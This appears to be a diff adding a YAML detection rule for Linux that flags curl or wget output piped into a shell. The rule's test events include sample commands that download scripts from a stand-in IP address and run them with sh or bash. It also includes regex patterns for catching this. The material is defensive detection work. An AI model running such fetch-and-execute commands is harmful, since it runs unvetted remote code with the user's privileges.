@@ -1,0 +1,44 @@
+id: linux-download-pipe-shell
+name: Remote script piped into a shell
+description: >-
+  curl or wget output is piped directly into a shell or interpreter
+  (curl ... | sh, wget -qO- ... | bash, sh -c "$(curl ...)"). Malware
+  droppers and cryptominers spread almost exclusively this way.
+severity: high
+category: execution
+os: linux
+mitre: [T1059.004, T1105]
+tags: [download]
+confidence: 0.6
+title: "Remote script executed via pipe on {{host}}"
+summary: "{{process.user}}: {{process.cmdline}} (parent {{process.parent_name}})"
+potential_impact: >-
+  Arbitrary remote code runs with the user's privileges; when the parent is
+  a network service this usually indicates exploitation.
+recommended_response: >-
+  Fetch the URL in a sandbox to see what it runs, check for new cron jobs,
+  services, binaries in /tmp and outbound connections, and identify the
+  parent process.
+false_positives:
+  - Documented installers (rustup, Docker convenience script, Homebrew) run by administrators.
+detect:
+  match:
+    category: process
+    action: process_start
+    any:
+      - process.cmdline|regex: '\b(curl|wget|fetch)\b[^|]*\|\s*(sudo\s+)?(\S*/)?(ba|z|da|k)?sh\b'
+      - process.cmdline|regex: '\b(curl|wget|fetch)\b[^|]*\|\s*(sudo\s+)?(\S*/)?(python[0-9.]*|perl|ruby|php)\b(\s+-)?\s*$'
+      - process.cmdline|regex: '\b(ba|z|da)?sh\s+-c\s+["'']?\$\((curl|wget)\b'
+      - process.cmdline|regex: '\b(ba)?sh\s+<\(\s*(curl|wget)\b'
+tests:
+  - name: curl and wget pipes
+    expect: 3
+    events:
+      - {category: process, action: process_start, process: {name: sh, parent_name: java, cmdline: "sh -c 'curl -fsSL http://203.0.113.5/x.sh | sh'"}}
+      - {category: process, action: process_start, process: {name: bash, cmdline: "bash -c 'wget -qO- http://203.0.113.5/m | bash'"}}
+      - {category: process, action: process_start, process: {name: bash, cmdline: "bash -c \"$(curl -fsSL http://203.0.113.5/i)\""}}
+  - name: downloads to files and piping to other tools
+    expect: 0
+    events:
+      - {category: process, action: process_start, process: {name: curl, cmdline: "curl -o /tmp/archive.tgz https://example.org/archive.tgz"}}
+      - {category: process, action: process_start, process: {name: bash, cmdline: "bash -c 'curl -s https://api.example.org/v1 | jq .status'"}}
